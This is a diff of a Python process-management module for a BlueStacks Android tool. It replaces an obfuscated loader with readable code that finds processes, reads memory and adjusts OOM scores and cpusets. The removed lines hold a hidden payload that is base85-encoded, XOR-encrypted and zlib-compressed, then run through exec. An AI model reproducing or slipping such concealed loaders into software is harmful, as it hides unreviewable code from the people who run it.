@@ -1,12 +1,161 @@
-# bss-android public build
-import base64 as _b, hashlib as _h, zlib as _z
-def _l(_p, _k):
-    _d, _key = _b.b85decode(_p), _b.b85decode(_k)
-    _o, _s, _i = bytearray(len(_d)), _h.sha256(_key).digest(), 0
-    while _i < len(_d):
-        for _j, _v in enumerate(_d[_i:_i + 32]):
-            _o[_i + _j] = _v ^ _s[_j]
-        _s = _h.sha256(_s + _key).digest()
-        _i += 32
-    return _z.decompress(_o).decode('utf-8')
-exec(compile(_l('S!^vXR_GdD=np$o43^D3xDkErdna7G>ry02TvVdGC8*;mC{jlVk+|ex!tY&=!vz3}GmCtR2JHCfbFxeN|BlM~+yw{>HtIGxUW6e@^Pk#eG28m&KJvH3fEr*la+Exfr=WxmJ0=fC>yxv43B1?;N@1-61OCCrCWHMMB*%usdK8kcs{68Hi}$<P13^Ju+J)1_$(9KSnu*#Tm!xHFvLyQvB{wrP=1d)JW+Q8ubkq0vnqK_+4{*EKheiDt>EqvP4{K?a{<9$*(Zcz;3zgmu>>6a@tJb5}GaMcvdT-gHrzVvVBxhNTH5+aHB<2Uvvi7t~t~)$AX&=^$qjLmuPy8Eb^&BVBofc5oP8zJ3M<^IW=v6+0mBhj^aHKth8@jMie{gxo5j2CfFPRF>Tt#&~eqPBX%5^Is|JM1+0vu>Nd|dDY5Z}hf=7S4xd3|dqF0_2^S34K-+YK2&RI3NhV%7*BZ87N_ETt4sXI6`zrakg%Imu`>WqK6u&!DU~SjFlcmDU^A7_@Rgt;??yv)SFdaz{9F5j_N|-Y7!?SGx}Lt~m3@p!L2g+O=K)7|!|-FZbJKVZAjH1&A;qms%mC<O9gE`HFrCO_|N5u_J~hq&N6k+CPJ}atxEsRV*3A0iqckpZhnUz!tP`gJOxeo_q|+VS0<$$v>Gbqxp3+=$LcuY46%R{)^3-^C;fh=<sI)IjJOyUU;Ux9LC?LbxmpFjM;4s6uwCMcFHOC@mjPU#8nu6fi&>IGJehIcoE(vmJ5x4UL3K6_V;^uu(rjxGlV1VH!9{PNT44T2Aj8W+X<?@IbD;MPne7m-NzmQEb%rU{y~B}ua!Mha|fG=EEEp;w^{N7CBU*}QX>tq8Ep%XdD>xR(fOgFpN#qwR8;D6>g&6o*U<1zn|ccGdN?f;Xx*69Jz=4H-cKG5vjktC@54sRd6boz#(fOz<j8<fY_Eaey|*nl9<o=xT(U{{PNX>9LJqQJ^mB#DIP^I_4+4RS2<txBXbV-2yWt+T-rtr<U+mBovM0;^A!TlnZJM3a_4IeFoo=Aj#F2eu0XB;-`0wzdUu5=Wvv85QAgg9CQ+hIHov|91<5&+o?<i8-$+zx0j1{r*_VhX?jmXQcjB(P8wc-k;GgLA@^kxDZFH(HN9@*DiNJQ8yX9a^>Ss>#m+CpXjg%;qpq&?LidvIs+zWz>gtgsWMNW^Hq$C=*3*FgKVQ?G7QGOm{jfnX2%H#<dJ5T5Plg|(%eTjR&!#8%pwg&d=%;sa=sCi$`LRI@@A@JGKoE)rDx)kiZT)Yx;?N`ker_B`lMXs1fQj8%qoPlHGnaWH)bR0uH&Lt5C-j$VNmI+iP#v}X*OtP?Y>T=s3&r`nbqShd-cj!IgLNFJ#gY02wNXhYX*zLPN{=%)cITt=k99#Hoow?yN5>|o;J?^lllpW0f83QK?!XeobYm&l$Qpw30(kckTSDzMeT6?Rbf1Q<8?x4Ov>A5c%eIj?0D)G0jQy?EFs(&@<A(0@%t10;7W%b|=?bfNcOUmgk9QEaxSi<8EqQNz^g6@fd^jvAC}RfaDqU8HJ~GLS-ZYRU9<HF9m5W6fWpx#h$N4Kvin_Z3g<M~>6DS7XT;7W5hZQtb0p<;srFG8OM^#(c>+@JYqK+R>m@Su`Gy4+KmtPd+rKfl8`3?E', '!BoD10T0sXUf*zl=C|Q&W(M}jy@N`y'), globals().get('__file__', '<bss_android/procs.py>'), 'exec'), globals())
+import ctypes
+import os
+import time
+from . import far
+from .common import FAR, root_env, run_root
+
+class Away(OSError):
+    pass
+PROC = '/proc'
+CPUSET = '/dev/cpuset'
+_known: dict[str, int] = {}
+_said: list = [-99.0, '']
+_took: list = [0.0]
+
+def _read(path: str) -> str:
+    with open(path, 'r', encoding='utf-8', errors='replace') as f:
+        return f.read()
+
+def _name(pid) -> str:
+    try:
+        return _read(f'{PROC}/{pid}/cmdline').split('\x00', 1)[0]
+    except OSError:
+        return ''
+
+def find(pkgs: list[str], direct: bool | None=None) -> dict[str, int]:
+    if not (bool(root_env()) if direct is None else direct):
+        return {p: v[0] for p, v in _from_ps(pkgs).items()}
+    out = {p: pid for p in pkgs if (pid := _known.get(p)) and _name(pid) == p}
+    if len(out) < len(pkgs):
+        for pid in os.listdir(PROC):
+            if pid.isdigit() and (name := _name(pid)) in pkgs:
+                out.setdefault(name, int(pid))
+    for p in pkgs:
+        _known.pop(p, None)
+    _known.update(out)
+    return out
+
+def _ps() -> str:
+    if FAR and time.monotonic() - _said[0] < 1:
+        return _said[1]
+    began = time.monotonic()
+    said = run_root('ps -A -o PID,RSS,NAME').stdout or ''
+    if FAR and (not said.strip()):
+        raise Away('bluestacks gives no answer')
+    _said[:], _took[:] = ((time.monotonic(), said), [time.monotonic() - began])
+    return said
+
+def heard() -> dict | None:
+    ago = time.monotonic() - _said[0]
+    return {'ago': round(ago, 1), 'ms': int(_took[0] * 1000)} if _said[1] else None
+
+def _from_ps(pkgs: list[str]) -> dict[str, tuple[int, float]]:
+    out = {}
+    for line in _ps().splitlines():
+        parts = line.split()
+        if len(parts) >= 3 and parts[0].isdigit() and parts[1].isdigit() and (parts[2] in pkgs):
+            out.setdefault(parts[2], (int(parts[0]), int(parts[1]) / 1024))
+    return out
+
+def running(pkgs: list[str]) -> dict[str, dict]:
+    if not root_env():
+        return {p: {'pid': pid, 'rss_mb': round(mb, 1)} for p, (pid, mb) in _from_ps(pkgs).items()}
+    return {p: {'pid': pid, 'rss_mb': round(rss_mb(pid) or 0, 1)} for p, pid in find(pkgs).items()}
+
+def rss_mb(pid: int) -> float | None:
+    try:
+        for line in _read(f'{PROC}/{pid}/status').splitlines():
+            if line.startswith('VmRSS:'):
+                return int(line.split()[1]) / 1024
+    except (OSError, ValueError, IndexError):
+        pass
+    return None
+
+def guard(pids: dict[str, int], adj: int) -> dict[str, int]:
+    out = {}
+    for pkg, pid in pids.items():
+        path = f'{PROC}/{pid}/oom_score_adj'
+        try:
+            if _read(path).strip() != str(int(adj)):
+                with open(path, 'w', encoding='utf-8') as f:
+                    f.write(str(int(adj)))
+            out[f'{pkg}:{pid}'] = int(adj)
+        except OSError:
+            pass
+    return out
+
+def group(pid: int) -> str | None:
+    if FAR:
+        return None
+    try:
+        return _read(f'{PROC}/{pid}/cpuset').strip()
+    except OSError:
+        return None
+
+def _cpus_file(group: str) -> str | None:
+    for name in ('cpuset.cpus', 'cpus'):
+        path = f"{CPUSET}/{group.strip('/')}/{name}".replace('//', '/')
+        if os.path.exists(path):
+            return path
+    return None
+
+def _cpus(group: str) -> str | None:
+    path = _cpus_file(group)
+    try:
+        return _read(path).strip() if path else None
+    except OSError:
+        return None
+
+def open_cores(pids: dict[str, int]) -> list[str]:
+    whole = _cpus('')
+    if not whole:
+        return []
+    done = []
+    for group in ('foreground', 'top-app'):
+        now = _cpus(group)
+        if now and now != whole:
+            try:
+                with open(_cpus_file(group), 'w', encoding='utf-8') as f:
+                    f.write(whole)
+            except OSError as e:
+                done.append(f'{group} stays at cores {now}: {type(e).__name__}')
+                continue
+            got = _cpus(group)
+            done.append(f'{group}: cores {now} -> {got}' if got == whole else f"{group} stays at cores {got}, it doesn't take {whole}")
+    for pkg, pid in pids.items():
+        try:
+            group = _read(f'{PROC}/{pid}/cpuset').strip()
+            if (_cpus(group) or whole) == whole:
+                continue
+            with open(f'{CPUSET}/foreground/cgroup.procs', 'w', encoding='utf-8') as f:
+                f.write(str(pid))
+            done.append(f'{pkg}: out of {group} (cores {_cpus(group)}) into /foreground')
+        except OSError as e:
+            done.append(f"{pkg} can't be moved: {type(e).__name__}")
+    return done
+
+class _SysInfo(ctypes.Structure):
+    _fields_ = [('uptime', ctypes.c_long), ('loads', ctypes.c_ulong * 3), *((n, ctypes.c_ulong) for n in ('total', 'free', 'shared', 'buffer', 'swap', 'swap_free')), ('procs', ctypes.c_ushort), ('pad', ctypes.c_ushort), ('high', ctypes.c_ulong), ('high_free', ctypes.c_ulong), ('unit', ctypes.c_uint)]
+
+def kernel_total_mb() -> int | None:
+    try:
+        s = _SysInfo()
+        return s.total * (s.unit or 1) >> 20 if ctypes.CDLL(None).sysinfo(ctypes.byref(s)) == 0 else None
+    except (OSError, AttributeError, TypeError):
+        return None
+
+def ram() -> dict:
+
+    def table(name: str) -> dict:
+        try:
+            return {p[0].rstrip(':'): int(p[1]) for line in (far.proc(name) if FAR else _read(f'{PROC}/{name}')).splitlines() if len((p := line.split())) >= 2 and p[1].isdigit()}
+        except OSError:
+            return {}
+    said = table('meminfo')
+    total, free = (said.get('MemTotal', 0) // 1024, said.get('MemAvailable', 0) // 1024)
+    real = None if FAR else kernel_total_mb()
+    if real and abs(real - total) > 256:
+        v, page = (table('vmstat'), os.sysconf('SC_PAGE_SIZE'))
+        free = sum((v.get(k, 0) for k in ('nr_free_pages', 'nr_active_file', 'nr_inactive_file', 'nr_slab_reclaimable'))) * page >> 20
+        total = real
+    return {'total_mb': total, 'free_mb': free}
